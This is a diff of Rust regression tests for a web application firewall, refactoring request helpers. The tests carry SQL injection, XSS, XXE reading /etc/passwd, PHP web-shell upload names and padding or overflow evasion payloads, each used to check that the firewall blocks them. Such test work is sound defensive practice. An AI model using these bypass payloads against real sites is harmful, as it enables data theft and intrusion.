     let query_pad = format!("pad={pad9k}&q=<script>alert(1)</script>");
-    let v_q_pad = eval_one(&make_req_raw(
-        "198.51.100.5",
-        "GET",
-        "/api/search",
-        &query_pad,
-        &[],
-        None,
-    ));
+    let v_q_pad = eval_one(&req_get("198.51.100.5", "/api/search", &query_pad));
     assert!(
         v_q_pad.request_score >= 8,
         "9 KiB padded Query XSS bypassed WAF: {v_q_pad:?}"
     );
 
     // 2. R3-CRIT-2: multipart/form-data text fields + folded Content-Disposition headers + binary upload zero-FP.
-    let mp_text_sqli = "--b3\r\nContent-Disposition: form-data; name=\"q\"\r\n\r\n1' UNION SELECT password FROM users--\r\n--b3--\r\n";
-    let v_mp_sqli = eval_one(&make_req_raw(
-        "198.51.100.6",
-        "POST",
-        "/api/form",
-        "",
-        &[("content-type", "multipart/form-data; boundary=b3")],
-        Some(mp_text_sqli.as_bytes()),
-    ));
+    let mp_ct = "multipart/form-data; boundary=b3";
+    let mp_text_sqli = b"--b3\r\nContent-Disposition: form-data; name=\"q\"\r\n\r\n1' UNION SELECT password FROM users--\r\n--b3--\r\n";
+    let v_mp_sqli = eval_one(&req_post("198.51.100.6", "/api/form", mp_ct, mp_text_sqli));
     assert!(
         v_mp_sqli.request_score >= 8,
         "multipart text field SQLi bypassed WAF: {v_mp_sqli:?}"
     );
 
-    let mp_text_xss = "--b3\r\nContent-Disposition: form-data; name=\"bio\"\r\n\r\n<script>alert(1)</script>\r\n--b3--\r\n";
-    let v_mp_xss = eval_one(&make_req_raw(
-        "198.51.100.7",
-        "POST",
-        "/api/form",
-        "",
-        &[("content-type", "multipart/form-data; boundary=b3")],
-        Some(mp_text_xss.as_bytes()),
-    ));
+    let mp_text_xss = b"--b3\r\nContent-Disposition: form-data; name=\"bio\"\r\n\r\n<script>alert(1)</script>\r\n--b3--\r\n";
+    let v_mp_xss = eval_one(&req_post("198.51.100.7", "/api/form", mp_ct, mp_text_xss));
     assert!(
         v_mp_xss.request_score >= 8,
         "multipart text field XSS bypassed WAF: {v_mp_xss:?}"
     );
 
-    let mp_folded = "--b3\r\nContent-Disposition: form-data; name=\"file\";\r\n filename=\"shell.php\"\r\nContent-Type: text/plain\r\n\r\nhello\r\n--b3--\r\n";
-    let v_mp_folded = eval_one(&make_req_raw(
-        "198.51.100.8",
-        "POST",
-        "/api/upload",
-        "",
-        &[("content-type", "multipart/form-data; boundary=b3")],
-        Some(mp_folded.as_bytes()),
-    ));
+    let mp_folded = b"--b3\r\nContent-Disposition: form-data; name=\"file\";\r\n filename=\"shell.php\"\r\nContent-Type: text/plain\r\n\r\nhello\r\n--b3--\r\n";
+    let v_mp_folded = eval_one(&req_post("198.51.100.8", "/api/upload", mp_ct, mp_folded));
     assert!(
         v_mp_folded.hits.iter().any(|h| h.id == "WAF-UPLOAD-001"),
         "folded multipart filename bypassed WAF-UPLOAD-001: {v_mp_folded:?}"
     );
 
-    let mp_bin_ok = "--b3\r\nContent-Disposition: form-data; name=\"img\"; filename=\"photo.jpg\"\r\nContent-Type: image/jpeg\r\n\r\nJFIF_BINARY_1' UNION SELECT 1--\r\n--b3--\r\n";
-    let v_mp_bin = eval_one(&make_req_raw(
-        "198.51.100.9",
-        "POST",
-        "/api/upload",
-        "",
-        &[("content-type", "multipart/form-data; boundary=b3")],
-        Some(mp_bin_ok.as_bytes()),
-    ));
+    let mp_bin_ok = b"--b3\r\nContent-Disposition: form-data; name=\"img\"; filename=\"photo.jpg\"\r\nContent-Type: image/jpeg\r\n\r\nJFIF_BINARY_1' UNION SELECT 1--\r\n--b3--\r\n";
+    let v_mp_bin = eval_one(&req_post("198.51.100.9", "/api/upload", mp_ct, mp_bin_ok));
     assert_eq!(
         v_mp_bin.effective_action,
         DefenseAction::Allow,
@@ -5659,26 +5222,22 @@ fn round3_waf_bypasses_padding_multipart_formkey_dupua_and_forensic_redaction() 
     );
 
     // 3. R3-CRIT-3: form-urlencoded body without `=` or with empty value must inspect parameter keys.
-    let v_form_no_eq = eval_one(&make_req_raw(
+    let v_form_no_eq = eval_one(&req_post(
         "198.51.100.10",
-        "POST",
         "/api/form",
-        "",
-        &[("content-type", "application/x-www-form-urlencoded")],
-        Some(b"1'+UNION+SELECT+password+FROM+users--"),
+        "application/x-www-form-urlencoded",
+        b"1'+UNION+SELECT+password+FROM+users--",
     ));
     assert!(
         v_form_no_eq.request_score >= 8,
         "form-urlencoded body without '=' bypassed WAF: {v_form_no_eq:?}"
     );
 
-    let v_form_empty_val = eval_one(&make_req_raw(
+    let v_form_empty_val = eval_one(&req_post(
         "198.51.100.11",
-        "POST",
         "/api/form",
-        "",
-        &[("content-type", "application/x-www-form-urlencoded")],
-        Some(b"<script>alert(1)</script>="),
+        "application/x-www-form-urlencoded",
+        b"<script>alert(1)</script>=",
     ));
     assert!(
         v_form_empty_val.request_score >= 8,
@@ -5705,13 +5264,10 @@ fn round3_waf_bypasses_padding_multipart_formkey_dupua_and_forensic_redaction() 
     );
 
     // 5. R3-STAB-2: Forensic query redaction hides sensitive query tokens & ForensicLimiter honors low max_eps.
-    let req_sec_q = make_req_raw(
+    let req_sec_q = req_get(
         "198.51.100.13",
-        "GET",
         "/api/oauth",
         "access_token=tok_live_secret_999&api_key=ak_secret_777&id=1'+UNION+SELECT+1--",
-        &[],
-        None,
     );
     let v_sec_q = eval_one(&req_sec_q);
     let ev = build_forensic_event("r3", &req_sec_q, &v_sec_q, &pol.forensic);
@@ -5745,10 +5301,7 @@ fn round3_waf_bypasses_padding_multipart_formkey_dupua_and_forensic_redaction() 
 #[test]
 fn round3_locked_merge_mcp_rollback_pinning_kill_guard_and_k8s_status() {
     use crate::defense::deception::HoneypotFallback;
-    use crate::gateway::controller::{Options, Resources};
     use crate::gateway::security_policy::Policies;
-    use crate::script::agent;
-    use kube::core::DynamicObject;
 
     // 1. R3-HIGH-2: Locked Gateway preserves extraHeaders & blocks forensic/honeypot weakening.
     let mut gw = full_owasp_policy(DefenseMode::Enforce);
@@ -5887,27 +5440,19 @@ fn round3_locked_merge_mcp_rollback_pinning_kill_guard_and_k8s_status() {
         serde_json::to_vec(&vec![&off_sha]).unwrap(),
     )
     .unwrap();
-    let mcp_rogue = agent::handle_mcp_message_with_guard(
-        &json!({
-            "jsonrpc": "2.0", "id": 91, "method": "tools/call",
-            "params": {
-                "name": "rgnix_defense_rollback",
-                "arguments": {
-                    "target_file": target.to_str().unwrap(),
-                    "history_dir": rogue_hist.to_str().unwrap(),
-                    "reason": "bypass-attempt"
-                }
-            }
-        }),
+    let mcp_rogue = mcp_call(
         &guard,
-    )
-    .unwrap();
+        91,
+        "rgnix_defense_rollback",
+        json!({
+            "target_file": target.to_str().unwrap(),
+            "history_dir": rogue_hist.to_str().unwrap(),
+            "reason": "bypass-attempt"
+        }),
+    );
     assert_eq!(mcp_rogue["result"]["isError"], true);
     assert!(
-        mcp_rogue["result"]["content"][0]["text"]
-            .as_str()
-            .unwrap()
-            .contains("DEFENSE_HISTORY_FORBIDDEN"),
+        mcp_text(&mcp_rogue).contains("DEFENSE_HISTORY_FORBIDDEN"),
         "MCP rollback must block arbitrary history_dir override: {mcp_rogue}"
     );
 
@@ -5934,7 +5479,6 @@ fn round3_locked_merge_mcp_rollback_pinning_kill_guard_and_k8s_status() {
     }
 
     // 4. R3-HIGH-4: Invalid Gateway SecurityPolicy propagates Accepted=False (GatewayPolicyInvalid) to Route SecurityPolicy status.
-    let dyn_obj = |val: Value| Arc::new(serde_json::from_value::<DynamicObject>(val).unwrap());
     let mut resources = Resources::new();
     resources.insert(
         "HTTPRoute".into(),
@@ -5970,20 +5514,7 @@ fn round3_locked_merge_mcp_rollback_pinning_kill_guard_and_k8s_status() {
         ],
     );
 
-    let opts = Options {
-        namespace: "edge".into(),
-        name: "main-gw".into(),
-        namespaces: vec![],
-        publish_namespace: "edge".into(),
-        publish_service: "edge".into(),
-        identity: "pod-1".into(),
-        http_port: 80,
-        https_port: 443,
-        identity_policy: Default::default(),
-        cache_zone: None,
-        upload_temp_dir: None,
-        artifact_policy: Default::default(),
-    };
+    let opts = k8s_options("edge", "main-gw", 80);
     let mut updates = Vec::new();
     let _policies = Policies::build(
         &resources,
@@ -6009,8 +5540,6 @@ fn round3_locked_merge_mcp_rollback_pinning_kill_guard_and_k8s_status() {
 
 #[test]
 fn prop_inv_oversized_padding_boundary_and_multipart_fields_never_bypass() {
-    use crate::defense::evaluate;
-
     let pol = full_owasp_policy(DefenseMode::Enforce);
     let compiled = pol.compile(Some("hp".into()), None).unwrap();
 
@@ -6031,57 +5560,18 @@ fn prop_inv_oversized_padding_boundary_and_multipart_fields_never_bypass() {
                 _ => "<!DOCTYPE x [<!ENTITY e SYSTEM \"file:///etc/passwd\">]>",
             };
             let req = match carrier {
-                0 => make_req_raw(
-                    "198.51.100.200",
-                    "POST",
-                    "/api/raw",
-                    "",
-                    &[("content-type", "text/plain")],
-                    Some(format!("{pad} {payload}").as_bytes()),
-                ),
-                1 => make_req_raw(
-                    "198.51.100.201",
-                    "POST",
-                    "/api/form",
-                    "",
-                    &[("content-type", "application/x-www-form-urlencoded")],
-                    Some(format!("p={pad}&x={payload}").as_bytes()),
-                ),
-                2 => make_req_raw(
-                    "198.51.100.202",
-                    "GET",
-                    "/api/search",
-                    &format!("p={pad}&x={payload}"),
-                    &[],
-                    None,
-                ),
-                3 => make_req_raw(
-                    "198.51.100.203",
-                    "GET",
-                    "/api/me",
-                    "",
-                    &[("cookie", &format!("p={pad}; x={payload}"))],
-                    None,
-                ),
-                _ => make_req_raw(
+                0 => req_post("198.51.100.200", "/api/raw", "text/plain", format!("{pad} {payload}").as_bytes()),
+                1 => req_post("198.51.100.201", "/api/form", "application/x-www-form-urlencoded", format!("p={pad}&x={payload}").as_bytes()),
+                2 => req_get("198.51.100.202", "/api/search", &format!("p={pad}&x={payload}")),
+                3 => make_req_raw("198.51.100.203", "GET", "/api/me", "", &[("cookie", &format!("p={pad}; x={payload}"))], None),
+                _ => req_post(
                     "198.51.100.204",
-                    "POST",
                     "/api/upload",
-                    "",
-                    &[("content-type", "multipart/form-data; boundary=propb")],
-                    Some(format!(
-                        "--propb\r\nContent-Disposition: form-data; name=\"pad\"\r\n\r\n{pad}\r\n--propb\r\nContent-Disposition: form-data; name=\"evil\"\r\n\r\n{payload}\r\n--propb--\r\n"
-                    ).as_bytes()),
+                    "multipart/form-data; boundary=propb",
+                    format!("--propb\r\nContent-Disposition: form-data; name=\"pad\"\r\n\r\n{pad}\r\n--propb\r\nContent-Disposition: form-data; name=\"evil\"\r\n\r\n{payload}\r\n--propb--\r\n").as_bytes(),
                 ),
             };
-            let v = evaluate(
-                &compiled,
-                "r3-prop",
-                &req,
-                None,
-                &TaintTable::new(64),
-                Instant::now(),
-            );
+            let v = eval_once(&compiled, &req);
             if v.request_score == 0 {
                 return Err(format!(
                     "padded/multipart attack bypassed WAF (pad={pad_len}, carrier={carrier}, atk={atk})"
@@ -6177,21 +5667,11 @@ fn waf_hardcoded_bypass_regressions_sqli_overflow_body256k_headers_and_uploads()
         ..Default::default()
     });
     let compiled = pol.compile(Some("honeypot:8080".into()), None).unwrap();
-    let eval = |req: &RequestData| {
-        let tt = TaintTable::new(64);
-        crate::defense::evaluate(&compiled, "r1", req, None, &tt, Instant::now())
-    };
+    let eval = |req: &RequestData| eval_once(&compiled, req);
 
     // P0 #1: >64 benign tokens before SQLi payload must NOT bypass WAF.
     let sqli_q = format!("id=a'{}+OR+1%3D1--", "+%2B+0".repeat(35));
-    let v_sqli = eval(&make_req(
-        "203.0.113.10",
-        "GET",
-        "/api/items",
-        &sqli_q,
-        BTreeMap::new(),
-        None,
-    ));
+    let v_sqli = eval(&req_get("203.0.113.10", "/api/items", &sqli_q));
     assert!(
         v_sqli.tags.contains("sqli") && v_sqli.effective_action != DefenseAction::Allow,
         "P0 #1 SQLi >64 token bypass failed: score={}, hits={:?}",
@@ -6203,13 +5683,11 @@ fn waf_hardcoded_bypass_regressions_sqli_overflow_body256k_headers_and_uploads()
     let mut json_pairs: Vec<String> = (0..65).map(|i| format!(r#""k{i}":"v{i}""#)).collect();
     json_pairs.push(r#""q":"1' UNION SELECT password FROM users--""#.into());
     let json_overflow_body = format!("{{{}}}", json_pairs.join(","));
-    let v_json = eval(&make_req(
+    let v_json = eval(&req_post(
         "203.0.113.11",
-        "POST",
         "/api/json",
-        "",
-        BTreeMap::from([("content-type".into(), "application/json".into())]),
-        Some(&json_overflow_body),
+        "application/json",
+        json_overflow_body.as_bytes(),
     ));
     assert!(
         v_json.hits.iter().any(|h| h.id == "WAF-PROTO-001"),
@@ -6226,12 +5704,12 @@ fn waf_hardcoded_bypass_regressions_sqli_overflow_body256k_headers_and_uploads()
     let mut cookies: Vec<String> = (0..130).map(|i| format!("c{i}=v{i}")).collect();
     cookies.push("evil=1' UNION SELECT 1,2--".into());
     let cookie_hdr = cookies.join("; ");
-    let v_cookie = eval(&make_req(
+    let v_cookie = eval(&make_req_raw(
         "203.0.113.12",
         "GET",
         "/api/cookie",
         "",
-        BTreeMap::from([("cookie".into(), cookie_hdr)]),
+        &[("cookie", &cookie_hdr)],
         None,
     ));
     assert!(
@@ -6253,16 +5731,11 @@ fn waf_hardcoded_bypass_regressions_sqli_overflow_body256k_headers_and_uploads()
         ));
     }
     mp.push_str("--B\r\nContent-Disposition: form-data; name=\"file\"; filename=\"shell.php\"\r\nContent-Type: text/plain\r\n\r\n<?php echo 1; ?>\r\n--B--\r\n");
-    let v_mp_ovf = eval(&make_req(
+    let v_mp_ovf = eval(&req_post(
         "203.0.113.13",
-        "POST",
         "/upload",
-        "",
-        BTreeMap::from([(
-            "content-type".into(),
-            "multipart/form-data; boundary=B".into(),
-        )]),
-        Some(&mp),
+        "multipart/form-data; boundary=B",
+        mp.as_bytes(),
     ));
     assert!(
         v_mp_ovf.hits.iter().any(|h| h.id == "WAF-PROTO-001"),
@@ -6279,16 +5752,11 @@ fn waf_hardcoded_bypass_regressions_sqli_overflow_body256k_headers_and_uploads()
     let mut form_pairs: Vec<String> = (0..130).map(|i| format!("k{i}=v{i}")).collect();
     form_pairs.push("evil=1%27+OR+1%3D1--".into());
     let form_overflow_body = form_pairs.join("&");
-    let v_form = eval(&make_req(
+    let v_form = eval(&req_post(
         "203.0.113.25",
-        "POST",
         "/api/form",
-        "",
-        BTreeMap::from([(
-            "content-type".into(),
-            "application/x-www-form-urlencoded".into(),
-        )]),
-        Some(&form_overflow_body),
+        "application/x-www-form-urlencoded",
+        form_overflow_body.as_bytes(),
     ));
     assert!(
         v_form.hits.iter().any(|h| h.id == "WAF-PROTO-001"),
@@ -6308,13 +5776,11 @@ fn waf_hardcoded_bypass_regressions_sqli_overflow_body256k_headers_and_uploads()
         "<!--{}--><!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><r>&xxe;</r>",
         "A".repeat(120 * 1024)
     );
-    let v_raw_big = eval(&make_req(
+    let v_raw_big = eval(&req_post(
         "203.0.113.14",
-        "POST",
         "/api/xml",
-        "",
-        BTreeMap::from([("content-type".into(), "application/xml".into())]),
-        Some(&xxe_200k),
+        "application/xml",
+        xxe_200k.as_bytes(),
     ));
     assert!(
         v_raw_big.tags.contains("xxe-ssti"),
@@ -6325,16 +5791,11 @@ fn waf_hardcoded_bypass_regressions_sqli_overflow_body256k_headers_and_uploads()
     let mp_big = format!(
         "--B\r\nContent-Disposition: form-data; name=\"pad\"\r\n\r\n{pad_70k}\r\n--B\r\nContent-Disposition: form-data; name=\"up\"; filename=\"backdoor.php\"\r\n\r\nbody\r\n--B--\r\n"
     );
-    let v_mp_big = eval(&make_req(
+    let v_mp_big = eval(&req_post(
         "203.0.113.15",
-        "POST",
         "/upload",
-        "",
-        BTreeMap::from([(
-            "content-type".into(),
-            "multipart/form-data; boundary=B".into(),
-        )]),
-        Some(&mp_big),
+        "multipart/form-data; boundary=B",
+        mp_big.as_bytes(),
     ));
     assert!(
         v_mp_big.hits.iter().any(|h| h.id == "WAF-UPLOAD-001"),
@@ -6346,13 +5807,11 @@ fn waf_hardcoded_bypass_regressions_sqli_overflow_body256k_headers_and_uploads()
         "{{\"pad\":\"{}\",\"x\":\"1' UNION SELECT password FROM users--\"",
         "a".repeat(90 * 1024)
     );
-    let v_json_big = eval(&make_req(
+    let v_json_big = eval(&req_post(
         "203.0.113.16",
-        "POST",
         "/api/json",
-        "",
-        BTreeMap::from([("content-type".into(), "application/json".into())]),
-        Some(&broken_json_big),
+        "application/json",
+        broken_json_big.as_bytes(),
     ));
     assert!(
         v_json_big.tags.contains("sqli"),
@@ -6362,12 +5821,12 @@ fn waf_hardcoded_bypass_regressions_sqli_overflow_body256k_headers_and_uploads()
 
     // P0 #5: Header fast-path catches `1)XOR 1=1` and `1)LIKE 1=1` SQLi.
     for hdr_payload in ["1)XOR 1=1", "1)LIKE 1=1"] {
-        let v_hdr = eval(&make_req(
+        let v_hdr = eval(&make_req_raw(
             "203.0.113.17",
             "GET",
             "/api/items",
             "",
-            BTreeMap::from([("referer".into(), hdr_payload.into())]),
+            &[("referer", hdr_payload)],
             None,
         ));
         assert!(
@@ -6379,97 +5838,76 @@ fn waf_hardcoded_bypass_regressions_sqli_overflow_body256k_headers_and_uploads()
 
     // P1 #7: Custom rules on `header:Authorization`, `header:X-API-Key`, and `header:Host`
     // fire automatically WITHOUT duplicating them into `waf.extraHeaders`.
-    let v_auth = eval(&make_req(
+    let v_auth = eval(&make_req_raw(
         "203.0.113.18",
         "GET",
         "/api/private",
         "",
-        BTreeMap::from([("authorization".into(), "Bearer leaked-secret".into())]),
+        &[("authorization", "Bearer leaked-secret")],
         None,
     ));
     assert_eq!(v_auth.effective_action, DefenseAction::Block);
     assert!(v_auth.hits.iter().any(|h| h.id == "VP-AUTH-001"));
 
-    let v_key = eval(&make_req(
+    let v_key = eval(&make_req_raw(
         "203.0.113.19",
         "GET",
         "/api/private",
         "",
-        BTreeMap::from([("x-api-key".into(), "compromised-key".into())]),
+        &[("x-api-key", "compromised-key")],
         None,
     ));
     assert_eq!(v_key.effective_action, DefenseAction::Block);
     assert!(v_key.hits.iter().any(|h| h.id == "VP-APIKEY-002"));
 
-    let mut host_req = make_req(
-        "203.0.113.20",
-        "GET",
-        "/api/private",
-        "",
-        BTreeMap::new(),
-        None,
-    );
+    let mut host_req = req_get("203.0.113.20", "/api/private", "");
     host_req.host = "evil.internal".into();
     let v_host = eval(&host_req);
     assert_eq!(v_host.effective_action, DefenseAction::Block);
     assert!(v_host.hits.iter().any(|h| h.id == "VP-HOST-003"));
 
     // P2 #16: Ory Hydra & benign uploads allowed; THC-Hydra & custom dangerousUploadExts enforced.
-    let v_ory = eval(&make_req(
+    let v_ory = eval(&make_req_raw(
         "203.0.113.21",
         "GET",
         "/oauth2/token",
         "",
-        BTreeMap::from([("user-agent".into(), "ory-hydra/2.2.0".into())]),
+        &[("user-agent", "ory-hydra/2.2.0")],
         None,
     ));
     assert_eq!(v_ory.effective_action, DefenseAction::Allow);
     assert!(!v_ory.tags.contains("scanner"));
 
-    let v_thc = eval(&make_req(
+    let v_thc = eval(&make_req_raw(
         "203.0.113.22",
         "GET",
         "/login",
         "",
-        BTreeMap::from([("user-agent".into(), "THC-Hydra/9.5".into())]),
+        &[("user-agent", "THC-Hydra/9.5")],
         None,
     ));
     assert!(v_thc.tags.contains("scanner"));
 
-    let benign_cert_mp = "--B\r\nContent-Disposition: form-data; name=\"cert\"; filename=\"client.cer\"\r\n\r\nCERT\r\n--B--\r\n";
-    let v_cer = eval(&make_req(
+    let benign_cert_mp = b"--B\r\nContent-Disposition: form-data; name=\"cert\"; filename=\"client.cer\"\r\n\r\nCERT\r\n--B--\r\n";
+    let v_cer = eval(&req_post(
         "203.0.113.23",
-        "POST",
         "/certs",
-        "",
-        BTreeMap::from([(
-            "content-type".into(),
-            "multipart/form-data; boundary=B".into(),
-        )]),
-        Some(benign_cert_mp),
+        "multipart/form-data; boundary=B",
+        benign_cert_mp,
     ));
     assert_eq!(v_cer.effective_action, DefenseAction::Allow);
 
     let mut custom_ext_pol = full_owasp_policy(DefenseMode::Enforce);
     custom_ext_pol.waf.dangerous_upload_exts = Some(vec!["cer".into(), "php".into()]);
     let compiled_cer = custom_ext_pol.compile(None, None).unwrap();
-    let v_cer_blocked = crate::defense::evaluate(
+    let v_cer_blocked = eval_once(
         &compiled_cer,
-        "r1",
-        &make_req(
+        &req_post(
             "203.0.113.24",
-            "POST",
             "/certs",
-            "",
-            BTreeMap::from([(
-                "content-type".into(),
-                "multipart/form-data; boundary=B".into(),
-            )]),
-            Some(benign_cert_mp),
+            "multipart/form-data; boundary=B",
+            benign_cert_mp,
         ),
-        None,
-        &TaintTable::new(64),
-        Instant::now(),
     );
     assert!(v_cer_blocked.hits.iter().any(|h| h.id == "WAF-UPLOAD-001"));
 }
